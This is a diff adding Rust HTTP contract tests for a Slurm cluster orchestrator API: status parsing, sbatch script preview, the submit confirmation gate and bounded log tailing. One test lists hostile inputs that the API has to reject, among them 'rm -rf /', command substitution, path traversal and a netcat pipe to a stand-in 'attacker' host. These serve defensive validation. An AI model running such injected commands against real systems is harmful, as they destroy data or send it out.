@@ -1,0 +1,330 @@
+//! HTTP contract tests for Phase A4: HPC / Slurm Cluster Orchestrator.
+//!
+//! Covers:
+//! - Offline / non-Slurm graceful fallback (`slurm_available: false`, HTTP 200)
+//! - Online Slurm queue & partition parsing
+//! - Reproducible `sbatch` preview generation across all supported astrophysics toolkits
+//! - Strict shell-injection & path-traversal rejection (HTTP 400)
+//! - Explicit confirmation gate (`confirm: true`) and offline 503 behavior on submit
+//! - Bounded safe tail reading and bad job ID rejection on `GET /api/cluster/jobs/{id}/logs`
+
+use axum::body::Body;
+use axum::http::{header, Request, StatusCode};
+use cgs_server::slurm_cluster::{
+    BoxFuture, SlurmBackend, SlurmBinariesStatus, SlurmClusterState, SUPPORTED_TOOLKITS,
+};
+use cgs_server::{build_router, AppState};
+use http_body_util::BodyExt;
+use std::path::{Path, PathBuf};
+use std::sync::Arc;
+use tower::ServiceExt;
+
+struct OfflineSlurmBackend;
+
+impl SlurmBackend for OfflineSlurmBackend {
+    fn probe_binaries(&self) -> SlurmBinariesStatus {
+        SlurmBinariesStatus {
+            squeue: false,
+            sinfo: false,
+            sacct: false,
+            sbatch: false,
+        }
+    }
+    fn query_squeue(&self) -> BoxFuture<'_, Result<String, String>> {
+        Box::pin(async { Err("squeue missing".to_string()) })
+    }
+    fn query_sinfo(&self) -> BoxFuture<'_, Result<String, String>> {
+        Box::pin(async { Err("sinfo missing".to_string()) })
+    }
+    fn submit_sbatch(&self, _script_path: &Path) -> BoxFuture<'_, Result<String, String>> {
+        Box::pin(async { Err("sbatch missing".to_string()) })
+    }
+}
+
+struct MockOnlineSlurmBackend;
+
+impl SlurmBackend for MockOnlineSlurmBackend {
+    fn probe_binaries(&self) -> SlurmBinariesStatus {
+        SlurmBinariesStatus {
+            squeue: true,
+            sinfo: true,
+            sacct: true,
+            sbatch: true,
+        }
+    }
+    fn query_squeue(&self) -> BoxFuture<'_, Result<String, String>> {
+        Box::pin(async {
+            Ok("420001|halosight_yt|public|RUNNING|0:12:34|02:00:00|1|16|sc060\n\
+                420002|halosight_rascas|gpu|PENDING|0:00|06:00:00|2|32|(Resources)\n"
+                .to_string())
+        })
+    }
+    fn query_sinfo(&self) -> BoxFuture<'_, Result<String, String>> {
+        Box::pin(async {
+            Ok("public*|up|7-00:00:00|60|mix|128|515558|(null)\n\
+                gpu|up|2-00:00:00|12|idle|48|515582|gpu:a100:4\n"
+                .to_string())
+        })
+    }
+    fn submit_sbatch(&self, script_path: &Path) -> BoxFuture<'_, Result<String, String>> {
+        let exists = script_path.is_file();
+        Box::pin(async move {
+            if !exists {
+                return Err("script file missing".to_string());
+            }
+            Ok("420099;sol\n".to_string())
+        })
+    }
+}
+
+fn make_test_app(backend: Arc<dyn SlurmBackend>, tag: &str) -> (axum::Router, PathBuf) {
+    let tmp = std::env::temp_dir().join(format!(
+        "cgs-pa4-slurm-{tag}-{}",
+        std::time::SystemTime::now()
+            .duration_since(std::time::UNIX_EPOCH)
+            .unwrap_or_default()
+            .as_nanos()
+    ));
+    let jobs_dir = tmp.join("slurm_jobs");
+    let _ = std::fs::create_dir_all(&jobs_dir);
+    let mut state = AppState::new(tmp.join("no-ui"), tmp.clone());
+    state.slurm_cluster = SlurmClusterState::with_backend(jobs_dir.clone(), backend);
+    (build_router(state), jobs_dir)
+}
+
+async fn send_json(
+    app: &axum::Router,
+    req: Request<Body>,
+) -> (StatusCode, serde_json::Value) {
+    let resp = app.clone().oneshot(req).await.unwrap();
+    let status = resp.status();
+    let bytes = resp.into_body().collect().await.unwrap().to_bytes();
+    let json: serde_json::Value = serde_json::from_slice(&bytes).unwrap_or_else(|e| {
+        panic!(
+            "Expected JSON (status={status}), got {:?}: {e}",
+            String::from_utf8_lossy(&bytes)
+        )
+    });
+    (status, json)
+}
+
+#[tokio::test]
+async fn cluster_status_offline_graceful_fallback() {
+    let (app, jobs_dir) = make_test_app(Arc::new(OfflineSlurmBackend), "offline");
+    let req = Request::builder()
+        .method("GET")
+        .uri("/api/cluster/status")
+        .body(Body::empty())
+        .unwrap();
+    let (status, json) = send_json(&app, req).await;
+    assert_eq!(status, StatusCode::OK);
+    assert_eq!(json["slurm_available"], false);
+    assert_eq!(json["binaries"]["sbatch"], false);
+    assert!(json["cpu_cores"].as_u64().unwrap_or(0) >= 1);
+    assert!(json["hostname"].as_str().is_some_and(|s| !s.is_empty()));
+    assert_eq!(json["active_jobs"].as_array().unwrap().len(), 0);
+    assert_eq!(json["partitions"].as_array().unwrap().len(), 0);
+    let _ = std::fs::remove_dir_all(jobs_dir.parent().unwrap());
+}
+
+#[tokio::test]
+async fn cluster_status_online_parses_queue_and_partitions() {
+    let (app, jobs_dir) = make_test_app(Arc::new(MockOnlineSlurmBackend), "online");
+    let req = Request::builder()
+        .method("GET")
+        .uri("/api/cluster/status")
+        .body(Body::empty())
+        .unwrap();
+    let (status, json) = send_json(&app, req).await;
+    assert_eq!(status, StatusCode::OK);
+    assert_eq!(json["slurm_available"], true);
+    assert_eq!(json["binaries"]["squeue"], true);
+    assert_eq!(json["active_jobs"].as_array().unwrap().len(), 2);
+    assert_eq!(json["active_jobs"][0]["job_id"], "420001");
+    assert_eq!(json["partitions"].as_array().unwrap().len(), 2);
+    assert_eq!(json["partitions"][1]["gres"], "gpu:a100:4");
+    let _ = std::fs::remove_dir_all(jobs_dir.parent().unwrap());
+}
+
+#[tokio::test]
+async fn sbatch_preview_supports_all_astrophysics_toolkits() {
+    let (app, jobs_dir) = make_test_app(Arc::new(OfflineSlurmBackend), "preview");
+    for toolkit in SUPPORTED_TOOLKITS {
+        let body = if *toolkit == "custom_python" {
+            serde_json::json!({
+                "toolkit": toolkit,
+                "partition": "public",
+                "nodes": 1,
+                "cpus_per_task": 8,
+                "mem_gb": 32,
+                "gpus": 1,
+                "gpu_type": "a100",
+                "walltime": "01:30:00",
+                "python_command": "scripts/run_cgm.py --snap snap_099.hdf5"
+            })
+        } else {
+            serde_json::json!({
+                "toolkit": toolkit,
+                "partition": "public",
+                "nodes": 1,
+                "cpus_per_task": 8,
+                "mem_gb": 32,
+                "gpus": 0,
+                "walltime": "02:00:00"
+            })
+        };
+        let req = Request::builder()
+            .method("POST")
+            .uri("/api/cluster/sbatch/preview")
+            .header(header::CONTENT_TYPE, "application/json")
+            .body(Body::from(body.to_string()))
+            .unwrap();
+        let (status, json) = send_json(&app, req).await;
+        assert_eq!(status, StatusCode::OK, "toolkit={toolkit}, resp={json}");
+        let script = json["script"].as_str().unwrap();
+        assert!(script.starts_with("#!/usr/bin/env bash\n"));
+        assert!(script.contains("#SBATCH --partition=public"));
+        assert!(script.contains("#SBATCH --cpus-per-task=8"));
+        assert!(script.contains("#SBATCH --mem=32G"));
+        assert!(script.contains("set -euo pipefail"));
+    }
+    let _ = std::fs::remove_dir_all(jobs_dir.parent().unwrap());
+}
+
+#[tokio::test]
+async fn sbatch_preview_rejects_shell_injection_and_traversal() {
+    let (app, jobs_dir) = make_test_app(Arc::new(OfflineSlurmBackend), "inject");
+    let bad_payloads = [
+        serde_json::json!({ "toolkit": "yt", "partition": "public; rm -rf /" }),
+        serde_json::json!({ "toolkit": "yt", "job_name": "ok\n#SBATCH --wrap=id" }),
+        serde_json::json!({ "toolkit": "yt", "output_dir": "../../etc" }),
+        serde_json::json!({ "toolkit": "yt", "input_path": "$(whoami).hdf5" }),
+        serde_json::json!({ "toolkit": "yt", "extra_args": ["--threads=4;id"] }),
+        serde_json::json!({ "toolkit": "yt", "walltime": "01:00:00 && id" }),
+        serde_json::json!({
+            "toolkit": "custom_python",
+            "python_command": "run.py | nc attacker 4444"
+        }),
+        serde_json::json!({ "toolkit": "unknown_tool" }),
+    ];
+
+    for payload in bad_payloads {
+        let req = Request::builder()
+            .method("POST")
+            .uri("/api/cluster/sbatch/preview")
+            .header(header::CONTENT_TYPE, "application/json")
+            .body(Body::from(payload.to_string()))
+            .unwrap();
+        let (status, json) = send_json(&app, req).await;
+        assert_eq!(status, StatusCode::BAD_REQUEST, "payload={payload}");
+        assert!(json["error"].is_string());
+    }
+    let _ = std::fs::remove_dir_all(jobs_dir.parent().unwrap());
+}
+
+#[tokio::test]
+async fn sbatch_submit_enforces_confirmation_gate_and_offline_503() {
+    // 1. Unconfirmed -> 400
+    let (offline_app, offline_dir) = make_test_app(Arc::new(OfflineSlurmBackend), "sub-off");
+    let req = Request::builder()
+        .method("POST")
+        .uri("/api/cluster/sbatch/submit")
+        .header(header::CONTENT_TYPE, "application/json")
+        .body(Body::from(
+            serde_json::json!({
+                "toolkit": "yt",
+                "confirm": false
+            })
+            .to_string(),
+        ))
+        .unwrap();
+    let (status, json) = send_json(&offline_app, req).await;
+    assert_eq!(status, StatusCode::BAD_REQUEST);
+    assert!(json["error"]
+        .as_str()
+        .unwrap()
+        .to_lowercase()
+        .contains("confirm"));
+
+    // 2. Confirmed on offline host -> 503
+    let req = Request::builder()
+        .method("POST")
+        .uri("/api/cluster/sbatch/submit")
+        .header(header::CONTENT_TYPE, "application/json")
+        .body(Body::from(
+            serde_json::json!({
+                "toolkit": "yt",
+                "confirm": true
+            })
+            .to_string(),
+        ))
+        .unwrap();
+    let (status, json) = send_json(&offline_app, req).await;
+    assert_eq!(status, StatusCode::SERVICE_UNAVAILABLE);
+    assert!(json["error"].is_string());
+    let _ = std::fs::remove_dir_all(offline_dir.parent().unwrap());
+
+    // 3. Confirmed on mock online cluster -> 200 + script written + logs readable
+    let (online_app, online_dir) = make_test_app(Arc::new(MockOnlineSlurmBackend), "sub-on");
+    let req = Request::builder()
+        .method("POST")
+        .uri("/api/cluster/sbatch/submit")
+        .header(header::CONTENT_TYPE, "application/json")
+        .body(Body::from(
+            serde_json::json!({
+                "toolkit": "cloudy",
+                "job_name": "cloudy_grid_test",
+                "partition": "public",
+                "cpus_per_task": 8,
+                "mem_gb": 32,
+                "walltime": "01:00:00",
+                "confirm": true
+            })
+            .to_string(),
+        ))
+        .unwrap();
+    let (status, json) = send_json(&online_app, req).await;
+    assert_eq!(status, StatusCode::OK, "resp={json}");
+    assert_eq!(json["job_id"], "420099");
+    let script_path = PathBuf::from(json["script_path"].as_str().unwrap());
+    let log_path = PathBuf::from(json["log_path"].as_str().unwrap());
+    assert!(script_path.is_file(), "sbatch script must be written to disk");
+
+    // Write synthetic multi-line stdout log and test bounded tail endpoint
+    let lines: Vec<String> = (1..=50).map(|i| format!("line-{i:02}")).collect();
+    std::fs::write(&log_path, lines.join("\n")).unwrap();
+
+    let log_req = Request::builder()
+        .method("GET")
+        .uri("/api/cluster/jobs/420099/logs?tail_lines=5")
+        .body(Body::empty())
+        .unwrap();
+    let (log_status, log_json) = send_json(&online_app, log_req).await;
+    assert_eq!(log_status, StatusCode::OK, "log_json={log_json}");
+    assert_eq!(log_json["job_id"], "420099");
+    assert_eq!(log_json["stdout_truncated"], true);
+    assert_eq!(
+        log_json["stdout"].as_str().unwrap(),
+        "line-46\nline-47\nline-48\nline-49\nline-50"
+    );
+
+    // Invalid job ID -> 400
+    let bad_req = Request::builder()
+        .method("GET")
+        .uri("/api/cluster/jobs/123;rm/logs")
+        .body(Body::empty())
+        .unwrap();
+    let (bad_status, _) = send_json(&online_app, bad_req).await;
+    assert_eq!(bad_status, StatusCode::BAD_REQUEST);
+
+    // Unknown job ID -> 404
+    let miss_req = Request::builder()
+        .method("GET")
+        .uri("/api/cluster/jobs/9999999/logs")
+        .body(Body::empty())
+        .unwrap();
+    let (miss_status, _) = send_json(&online_app, miss_req).await;
+    assert_eq!(miss_status, StatusCode::NOT_FOUND);
+
+    let _ = std::fs::remove_dir_all(online_dir.parent().unwrap());
+}
